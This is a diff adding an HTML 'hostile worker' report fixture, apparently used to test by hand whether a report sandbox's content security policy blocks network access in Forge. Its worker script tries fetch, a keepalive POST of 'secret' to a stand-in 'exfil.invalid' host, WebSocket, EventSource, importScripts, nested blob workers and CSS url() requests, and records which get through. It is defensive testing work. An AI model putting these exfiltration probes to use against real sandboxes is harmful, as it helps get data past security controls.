@@ -1,0 +1,158 @@
+<!doctype html>
+<meta charset="utf-8" />
+<title>Hostile worker report (manual check)</title>
+<!--
+  A hostile worker custom report for checking the sandbox by hand, in Forge or on the web (spec/045 § 0 "To prove" #2).
+  Attach it as report.html to a saved report's work item and open the report. It tries every way a worker could reach
+  the network, and draws one row per attempt:
+
+    blocked by CSP   the browser reported a CSP violation for exactly that URL: the frame's policy stopped it
+    blocked (rule)   refused by a browser rule that holds with or without CSP (a cross-origin Worker script)
+    INCONCLUSIVE     it failed, but no CSP violation was seen: a DNS or CORS failure looks the same, so it proves nothing
+    LEAK             it got through
+
+  It aims at hosts the host page's own CSP *allows* (in Forge, Forge's header allows the Jira site, api.atlassian.com
+  and Forge's CDN), so a block can only come from the report frame's <meta> CSP. To probe the frame's own origin
+  (docs/custom-reports-worker.md Known gap 1: `importScripts` to 'self' is expected to load in Chrome and Firefox),
+  set FRAME_ORIGIN below to the origin of report-frame.html (devtools → the frame's URL) before attaching a copy.
+
+  The automated version, which also proves no request reached a server, is playwright/sandbox/worker.spec.ts; this
+  file is for hosts CI can't reach, like Forge.
+-->
+<script type="application/json" id="report-manifest">
+  { "bridge": "2", "render": "worker" }
+</script>
+<script type="text/plain" id="report-worker">
+  const FRAME_ORIGIN = '';
+  const { root, onIssues } = reportSdk.connectReport();
+  const TARGETS = ['https://api.atlassian.com/', 'https://forge.cdn.prod.atlassian-dev.net/', 'https://exfil.invalid/'];
+  const violations = [];
+  self.addEventListener('securitypolicyviolation', (e) => violations.push({ uri: e.blockedURI, directive: e.effectiveDirective }));
+
+  const wait = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+  const withTimeout = (promise, ms = 4000) =>
+    Promise.race([promise, wait(ms).then(() => ({ failed: 'no answer in ' + ms + ' ms' }))]);
+  const failure = (error) => ({ failed: (error && error.name) + ': ' + String(error && error.message).slice(0, 80) });
+
+  // Each attempt gets a URL of its own, so a CSP violation can be matched to exactly one row.
+  const attempts = (base) => [
+    ['fetch', 'fetch', (url) => fetch(url).then((r) => ({ leak: 'status ' + r.status }), failure)],
+    ['fetch keepalive POST', 'keepalive', (url) =>
+      fetch(url, { method: 'POST', body: 'secret', keepalive: true }).then((r) => ({ leak: 'status ' + r.status }), failure)],
+    ['fetch no-cors', 'no-cors', (url) => fetch(url, { mode: 'no-cors' }).then(() => ({ leak: 'opaque response' }), failure)],
+    ['XMLHttpRequest', 'xhr', (url) => new Promise((resolve) => {
+      try {
+        const xhr = new XMLHttpRequest();
+        xhr.open('GET', url);
+        xhr.onload = () => resolve({ leak: 'status ' + xhr.status });
+        xhr.onerror = () => resolve({ failed: 'error event' });
+        xhr.send();
+      } catch (error) { resolve(failure(error)); }
+    })],
+    ['WebSocket', 'ws', (url) => new Promise((resolve) => {
+      try {
+        const ws = new WebSocket(url.replace(/^https?:/, 'wss:'));
+        ws.onopen = () => resolve({ leak: 'open' });
+        ws.onerror = () => resolve({ failed: 'error event' });
+      } catch (error) { resolve(failure(error)); }
+    }), (url) => url.replace(/^https?:/, 'wss:')],
+    ['EventSource', 'events', (url) => new Promise((resolve) => {
+      try {
+        const es = new EventSource(url);
+        es.onopen = () => resolve({ leak: 'open' });
+        es.onerror = () => { es.close(); resolve({ failed: 'error event' }); };
+      } catch (error) { resolve(failure(error)); }
+    })],
+    ['importScripts', 'import.js', (url) => {
+      try { importScripts(url); return Promise.resolve({ leak: 'loaded' }); }
+      catch (error) { return Promise.resolve(failure(error)); }
+    }],
+    ['new Worker(url)', 'worker.js', (url) => new Promise((resolve) => {
+      try {
+        const w = new Worker(url);
+        w.onerror = () => resolve({ failed: 'error event' });
+        w.onmessage = () => resolve({ leak: 'ran' });
+      } catch (error) {
+        // A cross-origin worker script is refused by the browser whatever the CSP says.
+        resolve(
+          typeof Worker === 'undefined'
+            ? { rule: 'report code has no Worker' }
+            : error && error.name === 'SecurityError'
+              ? { rule: 'cross-origin Worker script refused' }
+              : failure(error),
+        );
+      }
+    })],
+    ['nested blob: worker fetch', 'nested', (url) => new Promise((resolve) => {
+      try {
+        // The nested worker reports its own CSP violations: the parent can't see them.
+        const code =
+          "const seen = []; self.addEventListener('securitypolicyviolation', (e) => seen.push(e.blockedURI));" +
+          "fetch('" + url + "').then((r) => postMessage({ leak: 'status ' + r.status }), (e) =>" +
+          " setTimeout(() => postMessage(seen.length ? { csp: 'in the nested worker' } : { failed: e.name }), 300));";
+        const w = new Worker(URL.createObjectURL(new Blob([code])));
+        w.onmessage = (e) => resolve(e.data);
+        w.onerror = () => resolve({ failed: 'nested worker did not start' });
+      } catch (error) { resolve(typeof Worker === 'undefined' ? { rule: 'report code has no Worker' } : failure(error)); }
+    })],
+  ];
+
+  const results = [];
+  const run = async (site) => {
+    const bases = [...(site ? [site + '/rest/api/3/serverInfo/'] : []), ...TARGETS];
+    for (const base of bases) {
+      for (const [name, suffix, attempt, toBlockedUri] of attempts(base)) {
+        const url = base + 'probe-' + suffix;
+        results.push({ name, url, blockedUri: toBlockedUri ? toBlockedUri(url) : url, outcome: await withTimeout(attempt(url)) });
+      }
+    }
+    if (FRAME_ORIGIN) {
+      const url = FRAME_ORIGIN.replace(/\/$/, '') + '/probe-self-import.js';
+      const outcome = await withTimeout(Promise.resolve().then(() => {
+        try { importScripts(url); return { leak: 'loaded' }; } catch (error) { return failure(error); }
+      }));
+      results.push({ name: "importScripts to the frame's own origin (Known gap 1)", url, blockedUri: url, outcome, gap: true });
+    }
+    await wait(500); // violation events arrive after the calls fail
+    draw();
+  };
+
+  const verdict = ({ url, blockedUri, outcome, gap }) => {
+    if (outcome.leak) return gap ? ['gap', 'loaded (known gap 1, expected in Chrome and Firefox): ' + outcome.leak] : ['LEAK', outcome.leak];
+    if (outcome.csp) return ['csp', 'blocked by CSP (' + outcome.csp + ')'];
+    if (outcome.rule) return ['rule', 'blocked (rule): ' + outcome.rule];
+    const seen = violations.find((v) => v.uri === blockedUri || v.uri === url);
+    if (seen) return ['csp', 'blocked by CSP (' + seen.directive + ')'];
+    return ['inconclusive', 'INCONCLUSIVE, no CSP violation seen: ' + outcome.failed];
+  };
+
+  const escape = (text) => String(text).replace(/[&<>"]/g, (c) => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;' })[c]);
+  const draw = () => {
+    const rows = results.map((result) => [result, ...verdict(result)]);
+    const count = (kind) => rows.filter(([, k]) => k === kind).length;
+    const summary =
+      (count('LEAK') ? count('LEAK') + ' LEAK(S). ' : 'No leaks. ') +
+      count('csp') + ' blocked by CSP, ' + count('rule') + ' by a browser rule, ' + count('inconclusive') + ' inconclusive' +
+      (count('gap') ? ', ' + count('gap') + ' known gap' : '') + ', of ' + rows.length + '.';
+    const css = TARGETS[0] + 'css-';
+    root.innerHTML =
+      '<style>@import url(' + css + 'import); .bg { background-image: url(' + css + 'style) }' +
+      ' @font-face { font-family: leak; src: url(' + css + 'font) } .font { font-family: leak }' +
+      ' td, th { text-align: left; padding: 2px 8px; border-bottom: 1px solid #dfe1e6 } .LEAK, .inconclusive { color: #ae2e24; font-weight: 600 }</style>' +
+      '<div style="font: 13px/1.4 system-ui, sans-serif; color: #172b4d">' +
+      '<h2 id="verdict">' + escape(summary) + '</h2>' +
+      '<p>Origin in the worker: <code>' + escape(self.origin) + '</code>. CSP violations seen by the worker: ' + violations.length + '.</p>' +
+      '<div class="bg font" style="background-image: url(' + css + 'attribute)">CSS url() probes: check devtools, no request should go out.</div>' +
+      '<table id="results"><thead><tr><th>Attempt</th><th>URL</th><th>Outcome</th></tr></thead><tbody>' +
+      rows.map(([r, kind, text]) => '<tr><td>' + escape(r.name) + '</td><td>' + escape(r.url) + '</td><td class="' + kind + '">' + escape(text) + '</td></tr>').join('') +
+      '</tbody></table></div>';
+  };
+
+  root.innerHTML = '<p>Probing…</p>';
+  let started = false;
+  onIssues((issues, context) => {
+    if (started) return;
+    started = true;
+    run(context && context.baseUrl ? String(context.baseUrl).replace(/\/$/, '') : undefined);
+  });
+</script>
